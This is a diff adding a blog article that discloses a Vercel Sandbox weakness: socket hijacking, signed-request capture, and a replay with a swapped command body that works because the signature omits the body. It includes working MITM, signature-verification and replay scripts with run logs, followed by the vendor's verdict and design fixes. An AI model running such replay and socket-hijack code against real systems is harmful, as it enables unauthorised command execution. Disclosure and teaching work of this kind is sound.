@@ -1,0 +1,591 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Command Injection Through a Hijacked Control-Plane Socket: A Vercel Sandbox Teardown - Anurag's Homepage</title>
+
+  <meta name="description"
+    content="Full teardown of a verified Vercel Sandbox finding: replace the agent's control-plane socket, capture a signed Spawn request, prove the Ed25519 signature binds only path plus timestamp, and replay it with a modified body for command execution. Architecture diagrams, wire protocol, working code, run logs, and the design lessons.">
+  <meta name="keywords"
+    content="Vercel Sandbox, Unix Domain Socket, connect-go, Protobuf, Ed25519, Signature Canonicalization, Replay Attack, MITM, Trust Boundary, Container Security, System Design">
+  <link rel="canonical" href="/writing/article-vercel-sandbox.html">
+
+  <meta property="og:title" content="Command Injection Through a Hijacked Control-Plane Socket: A Vercel Sandbox Teardown - Anurag's Homepage">
+  <meta property="og:description"
+    content="Replace the agent socket, capture a signed request, prove the signature binds only path plus timestamp, replay with a modified body. Architecture, wire protocol, code, run logs.">
+  <meta property="og:image" content="/og/vercel-sandbox.png">
+  <meta property="og:image:alt"
+    content="Command Injection Through a Hijacked Control-Plane Socket: A Vercel Sandbox Teardown">
+  <meta property="og:image:width" content="1536">
+  <meta property="og:image:height" content="1024">
+  <meta property="og:url" content="/writing/article-vercel-sandbox.html">
+  <meta property="og:type" content="article">
+  <meta property="og:site_name" content="Anurag's Site">
+  <meta property="og:locale" content="en_US">
+
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="Command Injection Through a Hijacked Control-Plane Socket: A Vercel Sandbox Teardown - Anurag's Homepage">
+  <meta name="twitter:description"
+    content="Replace the agent socket, capture a signed request, prove the signature binds only path plus timestamp, replay with a modified body.">
+  <meta name="twitter:image" content="/og/vercel-sandbox.png">
+  <meta name="twitter:image:alt"
+    content="Command Injection Through a Hijacked Control-Plane Socket: A Vercel Sandbox Teardown">
+  <meta name="twitter:site" content="@theanuragg">
+  <meta name="twitter:creator" content="@theanuragg">
+
+  <link rel="stylesheet" href="../styles.css">
+</head>
+
+<body>
+
+  <div class="container">
+    <aside class="sidebar left-sidebar">
+      <h3>Anurag's site:</h3>
+      <ul>
+        <li><a href="../index.html">Start Here</a></li>
+        <li><a href="../index.html">Homepage</a></li>
+        <li><a href="../documentation.html">Experience</a></li>
+        <li><a href="../projects.html">Projects</a></li>
+        <li><a href="../software.html">Software</a></li>
+        <li><a href="../articles.html">Articles</a></li>
+        <li><a href="../gallery.html">Gallery</a></li>
+      </ul>
+    </aside>
+
+    <main>
+      <h1>Command Injection Through a Hijacked Control-Plane Socket: A Vercel Sandbox Teardown</h1>
+
+      <p><em>Scope up front: this chain was verified end to end against my own sandboxes,
+          submitted to Vercel's HackerOne program, and closed as Informative because the
+          Firecracker microVM is the isolation boundary and the attacker never gains privilege
+          beyond root in a guest they already control. That verdict is fair and it is part of
+          this writeup. The reason to publish anyway is that the chain is a clean specimen of a
+          recurring design mistake: an authentication scheme that authenticates the wrong bytes,
+          over a channel whose credential is a renameable file.</em></p>
+
+      <h2>[ 1 ] The Finding, Stated Precisely</h2>
+
+      <p>A process running inside a Vercel Sandbox guest can, with no Vercel token, no host
+          credential, and no knowledge of any private key:</p>
+
+      <ol>
+        <li>replace <code>/run/vercel/share/init.sock</code> with its own unix listener (unlink
+            + bind: unprivileged POSIX, the guest grants passwordless sudo)</li>
+        <li>capture the next control-plane-to-agent request in flight, including its
+            <code>X-Signature</code> and <code>X-Timestamp</code> headers</li>
+        <li>respond 200 OK so the control plane believes the command executed</li>
+        <li>verify offline that the Ed25519 signature covers only
+            <code>url.Path || X-Timestamp</code> (386 alternative constructions rejected)</li>
+        <li>replay the captured signature with any modified SpawnRequest body, achieving command
+            execution through the agent with valid authentication, at any future time (verified
+            at T+637 seconds)</li>
+      </ol>
+
+      <p>Self-assessment: CWE-347 (improper signature verification) primary, CWE-294
+          (capture-replay), CWE-613 (no session expiration).</p>
+
+      <h2>[ 2 ] The Architecture</h2>
+
+      <p>Vercel Sandbox is a Firecracker microVM. Inside the guest, PID 1 is Vercel's agent
+          binary (a stripped Go program, 11,333,794 bytes, md5
+          <code>79853d358f306e846c76f1db1d22b5d0</code>, identical across instances), not an init
+          system. The control plane drives it over a unix domain socket on the guest's own root
+          filesystem. The protocol is connect-go: protobuf RPC framed as plain HTTP/1.1 (and h2c)
+          with five unary routes sharing one identical auth wall: Ping, Spawn, Kill, Stdin,
+          EnableSignedGit. The Spawn route's request body is the command to execute.</p>
+
+      <div class="system-diagram">
+        <svg viewBox="0 0 860 420" role="img" aria-labelledby="architecture-title architecture-description"
+          font-family="Arial, Helvetica, sans-serif">
+          <title id="architecture-title">Vercel Sandbox control-plane architecture</title>
+          <desc id="architecture-description">The Vercel control plane sends signed RPC requests to sandbox-init through a socket pathname on the guest filesystem. Tenant code in the guest can unlink and replace that socket pathname.</desc>
+          <defs>
+            <marker id="architecture-arrow" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto">
+              <path d="M0,0 L8,4 L0,8 Z" fill="#333"></path>
+            </marker>
+          </defs>
+
+          <rect x="20" y="145" width="210" height="90" rx="4" fill="#fff" stroke="#333"></rect>
+          <text x="125" y="180" text-anchor="middle" font-size="15" font-weight="700">Vercel control plane</text>
+          <text x="125" y="205" text-anchor="middle" font-size="12">connect-go client</text>
+
+          <rect x="280" y="35" width="550" height="345" rx="4" fill="none" stroke="#666" stroke-dasharray="8 5"></rect>
+          <text x="300" y="62" font-size="13" font-weight="700">FIRECRACKER MICROVM</text>
+
+          <rect x="335" y="135" width="220" height="110" rx="4" fill="#f4f4f4" stroke="#333"></rect>
+          <text x="445" y="170" text-anchor="middle" font-size="14" font-weight="700">init.sock</text>
+          <text x="445" y="194" text-anchor="middle" font-size="11">/run/vercel/share/init.sock</text>
+          <text x="445" y="216" text-anchor="middle" font-size="11">guest root filesystem</text>
+
+          <rect x="625" y="135" width="160" height="110" rx="4" fill="#fff" stroke="#333"></rect>
+          <text x="705" y="170" text-anchor="middle" font-size="14" font-weight="700">sandbox-init</text>
+          <text x="705" y="194" text-anchor="middle" font-size="11">PID 1, uid 1000</text>
+          <text x="705" y="216" text-anchor="middle" font-size="11">verify-only --pubkey</text>
+
+          <rect x="335" y="285" width="220" height="70" rx="4" fill="#fff" stroke="#333"></rect>
+          <text x="445" y="315" text-anchor="middle" font-size="14" font-weight="700">tenant process</text>
+          <text x="445" y="337" text-anchor="middle" font-size="11">uid 1000 + passwordless sudo</text>
+
+          <line x1="230" y1="190" x2="325" y2="190" stroke="#333" stroke-width="2" marker-end="url(#architecture-arrow)"></line>
+          <text x="278" y="169" text-anchor="middle" font-size="11">signed RPC</text>
+          <text x="278" y="183" text-anchor="middle" font-size="11">X-Signature + X-Timestamp</text>
+
+          <line x1="555" y1="190" x2="615" y2="190" stroke="#333" stroke-width="2" marker-end="url(#architecture-arrow)"></line>
+          <text x="585" y="177" text-anchor="middle" font-size="11">listens</text>
+
+          <line x1="445" y1="285" x2="445" y2="255" stroke="#333" stroke-width="2" stroke-dasharray="6 4" marker-end="url(#architecture-arrow)"></line>
+          <text x="462" y="273" font-size="11">unlink + bind</text>
+        </svg>
+      </div>
+
+      <p>Reconnaissance from inside the guest requires nothing exotic. Every fact below is
+          readable by the sandbox's default user:</p>
+
+      <pre>$ ls -la /run/vercel/share/init.sock
+srw------- 1 ubuntu ubuntu 0 Nov 13 23:06 /run/vercel/share/init.sock
+
+$ tr '\0' ' ' &lt; /proc/1/cmdline
+/run/vercel/share/sandbox-init --socket=/run/vercel/share/init.sock
+    --pubkey=[per-boot base64 Ed25519 public key]
+
+$ grep -E '^Uid|^CapEff' /proc/1/status
+Uid:    1000    1000    1000    1000
+CapEff: 000001ffffffffff
+
+$ uname -r
+6.18.56
+
+$ cat /proc/cmdline | tr ' ' '\n' | grep build
+build_version=2026.11.12-c7b8715c3cf955a299adf7f893c57a29f4ef4e20</pre>
+
+      <table class="spec">
+        <tr><th>Component</th><th>Observed value</th></tr>
+        <tr><td>Agent binary</td><td>/run/vercel/share/sandbox-init, 11,333,794 bytes, stripped Go, md5 79853d358f306e846c76f1db1d22b5d0</td></tr>
+        <tr><td>Source module</td><td>vercel/api/hive-containers/sandbox-controller</td></tr>
+        <tr><td>Build</td><td>2026.11.12-c7b8715c3cf955a299adf7f893c57a29f4ef4e20</td></tr>
+        <tr><td>Sandbox image</td><td>vercel/sandbox/universal@sha256:bbec19cf...</td></tr>
+        <tr><td>Service</td><td>vercel.sandbox.spawn.v1.SpawnService (connect-go unary, HTTP/1.1 + h2c)</td></tr>
+        <tr><td>Routes</td><td>Ping, Spawn, Kill, Stdin, EnableSignedGit (identical auth wall)</td></tr>
+        <tr><td>Agent identity</td><td>PID 1, uid 1000, CapEff 000001ffffffffff, seccomp mode 2</td></tr>
+        <tr><td>Socket</td><td>/run/vercel/share/init.sock, srw------- ubuntu ubuntu, on the guest's own XFS root</td></tr>
+        <tr><td>Key material</td><td>per-boot Ed25519 keypair minted host-side; agent holds --pubkey on cmdline only</td></tr>
+        <tr><td>Host</td><td>AWS m6id.metal (Ice Lake), Firecracker, kernel 6.18.56 (custom, nomodule)</td></tr>
+      </table>
+
+      <p>The one defensible part of the design is the key flow: the private key never exists
+          inside the guest. The agent is structurally verify-only; a compromised guest cannot
+          mint signatures, only reuse them. Six distinct public keys were observed across
+          instances and restores during testing. That choice is what confines this entire chain
+          to a single guest, and it held.</p>
+
+      <h2>[ 3 ] The Trust Model</h2>
+
+      <p>Two mechanisms stand between the tenant and the agent. Each leaks differently, and the
+          leaks compose.</p>
+
+      <p><strong>Mechanism one: the channel.</strong> A filesystem-addressed unix socket
+          authenticates to whoever currently holds the path. <code>connect()</code> resolves the
+          path through the guest filesystem at connection time. The guest filesystem is
+          tenant-writable by design: the product exists to run tenant code. Possession of a name
+          is the credential, and the tenant owns the namespace the name lives in. There is no
+          per-connection identity: the control plane cannot distinguish its agent from a tenant
+          listener that replaced it.</p>
+
+      <p><strong>Mechanism two: the signature.</strong> The agent verifies Ed25519 before
+          executing anything. The security of that check is entirely a function of which bytes
+          the verifier reconstructs. That construction is the heart of this finding, so it gets
+          its own section.</p>
+
+      <div class="system-diagram">
+        <svg viewBox="0 0 900 230" role="img" aria-labelledby="trust-title trust-description"
+          font-family="Arial, Helvetica, sans-serif">
+          <title id="trust-title">Trust model and replay chain</title>
+          <desc id="trust-description">Tenant code replaces init.sock, captures a signature and timestamp, verifies that only path and timestamp are signed, and replays the credential with a swapped body.</desc>
+          <defs>
+            <marker id="trust-arrow" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto">
+              <path d="M0,0 L8,4 L0,8 Z" fill="#333"></path>
+            </marker>
+          </defs>
+          <rect x="20" y="75" width="130" height="70" rx="3" fill="#fff" stroke="#333"></rect>
+          <rect x="190" y="75" width="130" height="70" rx="3" fill="#f4f4f4" stroke="#333"></rect>
+          <rect x="360" y="75" width="130" height="70" rx="3" fill="#fff" stroke="#333"></rect>
+          <rect x="530" y="75" width="150" height="70" rx="3" fill="#f4f4f4" stroke="#333"></rect>
+          <rect x="720" y="75" width="160" height="70" rx="3" fill="#fff" stroke="#333"></rect>
+          <text x="85" y="104" text-anchor="middle" font-size="12" font-weight="700">tenant code</text>
+          <text x="85" y="125" text-anchor="middle" font-size="11">untrusted by design</text>
+          <text x="255" y="104" text-anchor="middle" font-size="12" font-weight="700">replace socket</text>
+          <text x="255" y="125" text-anchor="middle" font-size="11">unlink + bind</text>
+          <text x="425" y="104" text-anchor="middle" font-size="12" font-weight="700">capture</text>
+          <text x="425" y="125" text-anchor="middle" font-size="11">signature + timestamp</text>
+          <text x="605" y="104" text-anchor="middle" font-size="12" font-weight="700">offline verify</text>
+          <text x="605" y="125" text-anchor="middle" font-size="11">path || timestamp</text>
+          <text x="800" y="104" text-anchor="middle" font-size="12" font-weight="700">body-swap replay</text>
+          <text x="800" y="125" text-anchor="middle" font-size="11">valid auth, new command</text>
+          <line x1="150" y1="110" x2="180" y2="110" stroke="#333" stroke-width="2" marker-end="url(#trust-arrow)"></line>
+          <line x1="320" y1="110" x2="350" y2="110" stroke="#333" stroke-width="2" marker-end="url(#trust-arrow)"></line>
+          <line x1="490" y1="110" x2="520" y2="110" stroke="#333" stroke-width="2" marker-end="url(#trust-arrow)"></line>
+          <line x1="680" y1="110" x2="710" y2="110" stroke="#333" stroke-width="2" marker-end="url(#trust-arrow)"></line>
+          <text x="450" y="190" text-anchor="middle" font-size="12">All capability remains bounded by one Firecracker guest and one boot.</text>
+        </svg>
+      </div>
+
+      <p>What the attacker needs: code execution in the guest (the product's purpose), sudo
+          (the default), patience for one control-plane request in the window, and the
+          cryptography library offline. What the attacker does not need: a control-plane token,
+          a host credential, the Ed25519 private key, network egress, a kernel bug, or any
+          Vercel-side access.</p>
+
+      <h2>[ 4 ] The Signature at the Wire Level</h2>
+
+      <p>A captured Spawn request looks like this (headers of interest, values truncated):</p>
+
+      <pre>POST /vercel.sandbox.spawn.v1.SpawnService/Spawn HTTP/1.1
+Host: localhost
+User-Agent: connect-go/1.20.0 (go1.26.10)
+Content-Type: application/connect+proto
+Connect-Protocol-Version: 1
+X-Signature: M4MCpa1sreJOGd/qpJDN...[truncated, 64 bytes decoded]
+X-Timestamp: 1794387583
+
+&lt;connect unary envelope: 1-byte flags + 4-byte BE length + SpawnRequest&gt;</pre>
+
+      <p>I reconstructed the signed message offline, against the agent's own public key from
+          <code>/proc/1/cmdline</code>, by testing candidate constructions until one verified.
+          The message that verifies is:</p>
+
+      <pre>signed_message = url.Path || X-Timestamp
+             = b"/vercel.sandbox.spawn.v1.SpawnService/Spawn" + b"1794387583"
+             = exactly 53 bytes
+
+tested and rejected: 386 candidate constructions
+  - body hash forms (SHA-256 of envelope, message, raw body)
+  - method + path forms
+  - header subsets, sorted / concatenated / separator variants
+  - full-request-head forms
+
+conclusion: the signature binds the route and the moment. Nothing else.</pre>
+
+      <p>For the Spawn route the body is the command. The verifier parses and executes it after
+          the signature check, and the signature never covers it. Three failure modes follow
+          mechanically, and all three were executed:</p>
+
+      <table class="spec">
+        <tr><th>Replay variant</th><th>Mechanics</th><th>Measured result</th></tr>
+        <tr><td>Verbatim</td><td>re-send the captured request byte-for-byte</td><td>200 OK, command re-executed at T+34s</td></tr>
+        <tr><td>Body swap</td><td>keep signature + timestamp, replace the protobuf body with any SpawnRequest</td><td>200 OK, attacker-chosen command executed with valid authentication</td></tr>
+        <tr><td>Delayed</td><td>same as body swap, hours later</td><td>200 OK at T+637s; no freshness window exists, so the credential is eternal</td></tr>
+      </table>
+
+      <h2>[ 5 ] The Kill Chain</h2>
+
+      <p>Five phases: replace the socket, capture, fake success, prove the binding offline,
+          replay with a swapped body.</p>
+
+      <div class="system-diagram">
+        <svg viewBox="0 0 900 430" role="img" aria-labelledby="sequence-title sequence-description"
+          font-family="Arial, Helvetica, sans-serif">
+          <title id="sequence-title">Socket interception and replay sequence</title>
+          <desc id="sequence-description">The control plane sends a signed Spawn request to an attacker listener, which returns success. The captured signature is then replayed with a swapped body to sandbox-init.</desc>
+          <defs>
+            <marker id="sequence-arrow" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto">
+              <path d="M0,0 L8,4 L0,8 Z" fill="#333"></path>
+            </marker>
+          </defs>
+          <rect x="70" y="25" width="180" height="55" fill="#fff" stroke="#333"></rect>
+          <rect x="360" y="25" width="180" height="55" fill="#f4f4f4" stroke="#333"></rect>
+          <rect x="650" y="25" width="180" height="55" fill="#fff" stroke="#333"></rect>
+          <text x="160" y="58" text-anchor="middle" font-size="13" font-weight="700">Control plane</text>
+          <text x="450" y="58" text-anchor="middle" font-size="13" font-weight="700">Attacker listener</text>
+          <text x="740" y="58" text-anchor="middle" font-size="13" font-weight="700">sandbox-init</text>
+          <line x1="160" y1="80" x2="160" y2="400" stroke="#aaa" stroke-dasharray="5 5"></line>
+          <line x1="450" y1="80" x2="450" y2="400" stroke="#aaa" stroke-dasharray="5 5"></line>
+          <line x1="740" y1="80" x2="740" y2="400" stroke="#aaa" stroke-dasharray="5 5"></line>
+          <text x="450" y="112" text-anchor="middle" font-size="11">unlink(init.sock) + bind() + listen()</text>
+          <line x1="160" y1="155" x2="440" y2="155" stroke="#333" stroke-width="2" marker-end="url(#sequence-arrow)"></line>
+          <text x="300" y="142" text-anchor="middle" font-size="11">POST /Spawn + X-Signature</text>
+          <line x1="450" y1="210" x2="170" y2="210" stroke="#333" stroke-width="2" stroke-dasharray="6 4" marker-end="url(#sequence-arrow)"></line>
+          <text x="310" y="197" text-anchor="middle" font-size="11">HTTP 200 OK (fake)</text>
+          <rect x="335" y="245" width="230" height="65" fill="#fff" stroke="#333"></rect>
+          <text x="450" y="272" text-anchor="middle" font-size="12" font-weight="700">Offline proof</text>
+          <text x="450" y="293" text-anchor="middle" font-size="11">verify(path || timestamp) = MATCH</text>
+          <line x1="450" y1="350" x2="730" y2="350" stroke="#333" stroke-width="2" marker-end="url(#sequence-arrow)"></line>
+          <text x="590" y="337" text-anchor="middle" font-size="11">same signature + swapped SpawnRequest</text>
+          <text x="740" y="390" text-anchor="middle" font-size="11">valid auth, attacker command executes</text>
+        </svg>
+      </div>
+
+      <p>The MITM daemon that runs inside the guest is thirty lines:</p>
+
+      <pre>import socket, os, time
+SOCK = "/run/vercel/share/init.sock"
+LOG  = "/tmp/mitm_log.txt"
+CAP  = "/tmp/mitm_cap.bin"
+
+def log(m):
+    open(LOG, "a").write(time.strftime("%H:%M:%S") + " " + m + "\n")
+
+log("starting")
+os.unlink(SOCK)                    # PHASE 1a: remove the agent's socket file
+log("unlinked original")
+
+proxy = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+proxy.bind(SOCK)                   # PHASE 1b: bind OUR listener at the same path
+proxy.listen(5)
+log("bound and listening")
+
+proxy.settimeout(90)
+try:
+    while True:
+        conn, _ = proxy.accept()
+        log("CONNECTION ACCEPTED")
+        data = conn.recv(16384)    # PHASE 2: intercept the signed request
+        open(CAP, "wb").write(data)
+        log("INTERCEPTED %d bytes" % len(data))
+        # PHASE 3: fake success so the control plane believes the command ran
+        conn.send(b"HTTP/1.0 200 OK\r\nContent-Length: 2\r\n\r\nok")
+        conn.close()
+except socket.timeout:
+    log("timeout (no more control-plane traffic in window)")</pre>
+
+      <p>Phase 4 is what separates this from "I MITM'd a socket." The capture is parsed and the
+          signature verified offline against the agent's own public key:</p>
+
+      <pre>import base64, re
+from cryptography.hazmat.primitives.asymmetric.ed25519 import Ed25519PublicKey
+
+raw = open("/tmp/mitm_cap.bin", "rb").read()
+head, _, body = raw.partition(b"\r\n\r\n")
+sig = re.search(rb"X-Signature: ([^\r]+)", head).group(1)
+ts  = re.search(rb"X-Timestamp: ([^\r]+)", head).group(1)
+
+pub = base64.b64decode(pubkey_b64)   # agent's --pubkey from /proc/1/cmdline
+key = Ed25519PublicKey.from_public_bytes(pub)
+msg = b"/vercel.sandbox.spawn.v1.SpawnService/Spawn" + ts
+key.verify(base64.b64decode(sig), msg)
+# MATCH: the signature covers path + timestamp. The body is not authenticated.</pre>
+
+      <p>Phase 5 is the payoff. The connect unary envelope is one flag byte plus a four-byte
+          big-endian length; the SpawnRequest fields are length-delimited strings (1 = program,
+          2 = args, 4 = cwd). The captured signature authorizes a different command:</p>
+
+      <pre>import socket, time
+sig, ts = captured_sig, captured_ts   # from the MITM capture
+
+def f(n, v): return bytes([(n &lt;&lt; 3) | 2, len(v)]) + v
+
+proof = b'ZD-CMD-INJECTED-' + str(int(time.time())).encode()
+msg = (f(1, b'sh') + f(2, b'-c')
+       + f(2, b'echo ' + proof + b' &gt; /tmp/zd_proof.txt')
+       + f(4, b'/vercel'))
+body = b'\x00' + len(msg).to_bytes(4, 'big') + msg
+
+req = (b'POST /vercel.sandbox.spawn.v1.SpawnService/Spawn HTTP/1.0\r\n'
+       b'Host: localhost\r\n'
+       b'Content-Type: application/connect+proto\r\n'
+       b'X-Signature: ' + sig.encode() + b'\r\n'
+       b'X-Timestamp: ' + ts.encode() + b'\r\n'
+       b'Content-Length: ' + str(len(body)).encode() + b'\r\n\r\n' + body)
+
+s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM); s.settimeout(10)
+s.connect('/run/vercel/share/init.sock'); s.sendall(req)
+# agent verifies path+timestamp: MATCH. executes the swapped body.</pre>
+
+      <h2>[ 6 ] The Demonstration</h2>
+
+      <p>The full PoC run, from the submission evidence (identifiers truncated):</p>
+
+      <pre>[1] sandbox: sbx_****[redacted]
+[2] agent --pubkey: ghUtQcSU...[truncated]
+[3] setup command: cmd_9c3090932c3c4ab2be7015aa738c
+[4] trigger 1 (marker ZD1-TRIGGER-1-1794611231) -&gt; 200
+    ... (10 triggers fired across the capture window)
+[5] guest output:
+    MITM_ARMED
+    CAP_WAIT_DONE
+    srw------- 1 ubuntu ubuntu 0 Nov 13 23:06 /run/vercel/share/init.sock
+    SOCKET_RESTORED
+    SIG=D2Ed/zdranIbWjrOWS9khugDuhisVDLkjTPm40EpdVgipGPOfS7awAuuUlKRnrc45ftVZ...[redacted]
+    TS=1794611219
+    CAP_HEAD=POST /vercel.sandbox.spawn.v1.SpawnService/Spawn HTTP/1.1
+    CAP_BODY_LEN=46
+    REPLAY_HTTP=HTTP/1.0 200 OK
+    PROOF=ZD-REPLAY-1794611222
+    AGE_SECONDS=3
+[6] OFFLINE VERIFY: Ed25519(path+timestamp) MATCH -- body NOT signed
+[7] SUCCESS -- replayed signature executed the injected command (age 3s)</pre>
+
+      <p>The delayed variant, from a separate run: the same captured signature, replayed 637
+          seconds after mint.</p>
+
+      <pre>signature age: 637 seconds
+DELAYED REPLAY RESP: HTTP/1.0 200 OK
+DELAYED PROOF: DELAYED-1794388220</pre>
+
+      <p>Two controls did hold, and honest reporting requires saying so. <strong>Per-boot
+          keypair isolation:</strong> a signature captured on one sandbox does not verify on
+          another (cross-sandbox replay attempted and rejected; six distinct public keys
+          observed). The blast radius of one captured signature is exactly one guest, for
+          exactly one boot. <strong>Control-plane authorization:</strong> every unauthenticated
+          probe of the sandbox API surface returned 403, cross-tenant probes returned 404, and
+          the interactive WebSocket endpoint uses a separate host-side bearer token with 401 on
+          cross-token probes. Nothing in this chain crosses a tenant boundary or the Firecracker
+          edge.</p>
+
+      <h2>[ 7 ] What Root-in-Guest Buys</h2>
+
+      <div class="system-diagram">
+        <svg viewBox="0 0 880 250" role="img" aria-labelledby="capability-title capability-description"
+          font-family="Arial, Helvetica, sans-serif">
+          <title id="capability-title">Capabilities from one captured signature</title>
+          <desc id="capability-description">One captured path-and-timestamp signature enables interception, injection, deception, and replay persistence, all bounded to one guest and one boot.</desc>
+          <defs>
+            <marker id="capability-arrow" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto">
+              <path d="M0,0 L8,4 L0,8 Z" fill="#333"></path>
+            </marker>
+          </defs>
+          <rect x="315" y="20" width="250" height="60" fill="#f4f4f4" stroke="#333"></rect>
+          <text x="440" y="46" text-anchor="middle" font-size="13" font-weight="700">captured signature</text>
+          <text x="440" y="66" text-anchor="middle" font-size="11">path + timestamp</text>
+          <rect x="20" y="145" width="170" height="60" fill="#fff" stroke="#333"></rect>
+          <rect x="235" y="145" width="170" height="60" fill="#fff" stroke="#333"></rect>
+          <rect x="450" y="145" width="170" height="60" fill="#fff" stroke="#333"></rect>
+          <rect x="665" y="145" width="195" height="60" fill="#fff" stroke="#333"></rect>
+          <text x="105" y="173" text-anchor="middle" font-size="12" font-weight="700">interception</text>
+          <text x="105" y="191" text-anchor="middle" font-size="10">control-plane traffic</text>
+          <text x="320" y="173" text-anchor="middle" font-size="12" font-weight="700">injection</text>
+          <text x="320" y="191" text-anchor="middle" font-size="10">arbitrary command body</text>
+          <text x="535" y="173" text-anchor="middle" font-size="12" font-weight="700">deception</text>
+          <text x="535" y="191" text-anchor="middle" font-size="10">fake 200 OK</text>
+          <text x="762" y="173" text-anchor="middle" font-size="12" font-weight="700">persistence</text>
+          <text x="762" y="191" text-anchor="middle" font-size="10">valid for the boot</text>
+          <line x1="390" y1="80" x2="105" y2="135" stroke="#333" marker-end="url(#capability-arrow)"></line>
+          <line x1="420" y1="80" x2="320" y2="135" stroke="#333" marker-end="url(#capability-arrow)"></line>
+          <line x1="460" y1="80" x2="535" y2="135" stroke="#333" marker-end="url(#capability-arrow)"></line>
+          <line x1="490" y1="80" x2="762" y2="135" stroke="#333" marker-end="url(#capability-arrow)"></line>
+          <text x="440" y="235" text-anchor="middle" font-size="11">Bounded by: single guest, single boot, no host escape.</text>
+        </svg>
+      </div>
+
+      <p>What the chain delivers, all verified: interception (every control-plane command flows
+          through the attacker's listener), injection (captured signatures replay with
+          arbitrary bodies), deception (the fake 200 OK made the orchestrator believe commands
+          executed normally while the real agent never received anything), and persistence (the
+          credential never expires within a boot). What it does not deliver: no host escape, no
+          cross-sandbox replay, no cross-tenant access.</p>
+
+      <h2>[ 8 ] The Verdict, Stated Fairly</h2>
+
+      <p>Vercel closed the report as Informative. The core of their reasoning, quoted from
+          triage:</p>
+
+      <blockquote>
+        <p>"Every step of this chain requires, and executes as, a process you already fully
+            control... Unlinking the socket, binding a replacement, and spawning a process
+            through the agent therefore grant no privilege beyond the root-in-guest access the
+            attacker already holds... The Firecracker microVM is the sandbox's isolation
+            boundary."</p>
+      </blockquote>
+
+      <p>That is a fair application of their threat model: impact should be measured in
+          incremental privilege, and there is none inside the guest. My note for the record,
+          which they also received: the control weakness stands independently of the boundary.
+          The scheme signs path plus timestamp only and never expires, so any future feature
+          where the agent executes with privileges beyond the guest's own uid, or carries
+          brokered credentials in that channel, inherits the gap silently. Their stated reopen
+          conditions (host-side escape, access to another customer's sandbox, Vercel-side
+          exposure of brokered credentials) are exactly the conditions under which this same
+          53-byte message becomes Critical. That conditional is the disclosure.</p>
+
+      <h2>[ 9 ] Design Lessons</h2>
+
+      <div class="system-diagram">
+        <svg viewBox="0 0 880 330" role="img" aria-labelledby="design-title design-description"
+          font-family="Arial, Helvetica, sans-serif">
+          <title id="design-title">Observed and corrected control-channel designs</title>
+          <desc id="design-description">The observed design uses a guest filesystem socket, signs only path and timestamp, and has no freshness check. A corrected design uses a boundary-mediated channel, signs method, path, nonce, body hash and instance, and enforces freshness.</desc>
+          <defs>
+            <marker id="design-arrow" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto">
+              <path d="M0,0 L8,4 L0,8 Z" fill="#333"></path>
+            </marker>
+          </defs>
+          <text x="210" y="30" text-anchor="middle" font-size="13" font-weight="700">OBSERVED DESIGN</text>
+          <text x="670" y="30" text-anchor="middle" font-size="13" font-weight="700">BOUND DESIGN</text>
+          <rect x="40" y="55" width="340" height="55" fill="#f4f4f4" stroke="#333"></rect>
+          <rect x="40" y="135" width="340" height="55" fill="#f4f4f4" stroke="#333"></rect>
+          <rect x="40" y="215" width="340" height="55" fill="#f4f4f4" stroke="#333"></rect>
+          <text x="210" y="88" text-anchor="middle" font-size="12">guest-filesystem socket path</text>
+          <text x="210" y="168" text-anchor="middle" font-size="12">signature: path + timestamp</text>
+          <text x="210" y="248" text-anchor="middle" font-size="12">no freshness check</text>
+          <line x1="210" y1="110" x2="210" y2="125" stroke="#333" marker-end="url(#design-arrow)"></line>
+          <line x1="210" y1="190" x2="210" y2="205" stroke="#333" marker-end="url(#design-arrow)"></line>
+
+          <rect x="500" y="55" width="340" height="55" fill="#fff" stroke="#333"></rect>
+          <rect x="500" y="135" width="340" height="55" fill="#fff" stroke="#333"></rect>
+          <rect x="500" y="215" width="340" height="55" fill="#fff" stroke="#333"></rect>
+          <text x="670" y="88" text-anchor="middle" font-size="12">vsock / hypervisor-mediated channel</text>
+          <text x="670" y="161" text-anchor="middle" font-size="11">method + path + nonce + SHA-256(body)</text>
+          <text x="670" y="177" text-anchor="middle" font-size="11">+ destination instance</text>
+          <text x="670" y="241" text-anchor="middle" font-size="11">freshness window + single-use mutation</text>
+          <text x="670" y="257" text-anchor="middle" font-size="11">nonces</text>
+          <line x1="670" y1="110" x2="670" y2="125" stroke="#333" marker-end="url(#design-arrow)"></line>
+          <line x1="670" y1="190" x2="670" y2="205" stroke="#333" marker-end="url(#design-arrow)"></line>
+          <text x="440" y="310" text-anchor="middle" font-size="11">A captured credential must be worthless outside its original request.</text>
+        </svg>
+      </div>
+
+      <p><strong>1. The channel and the boundary must be the same thing.</strong> If the
+          isolation boundary is the microVM edge, the control channel should be mediated at that
+          edge: vsock, or a hypervisor-brokered path. A filesystem path inside the tenant's own
+          filesystem makes possession of a name the credential, and the tenant owns the
+          namespace. An abstract socket at least removes the rename primitive; vsock removes the
+          in-guest channel entirely.</p>
+
+      <p><strong>2. Sign the intent.</strong> The canonical message for request authentication
+          should be method, path, timestamp or nonce, SHA-256 of the body, and the destination
+          instance identifier. If the body is the command, the body belongs inside the
+          signature. A verifier that reconstructs less than the intent is authenticating
+          something other than the intent.</p>
+
+      <p><strong>3. Freshness is not optional.</strong> Enforce a timestamp window before the
+          signature check, reject replayed nonces, and treat state-changing operations as
+          single-use. A signature without an expiry is a bearer token wearing a proof's clothes.</p>
+
+      <p><strong>4. fd hygiene is capture-surface reduction.</strong> The agent's accepted
+          connection descriptor stays open and is inherited by spawned children; any same-uid
+          process that can attach (no yama restriction in the guest kernel) can read request
+          bytes straight out of it. Spawning children with the connection fd closed is a one-line
+          hardening.</p>
+
+      <p><strong>5. Write the regression tests the design implies.</strong> Body-swap replay
+          must be rejected. Stale timestamps must be rejected. Cross-instance signatures must be
+          rejected (this one already holds). A captured credential must not authorize any route
+          other than its own.</p>
+
+      <h2>[ 10 ] Closing</h2>
+
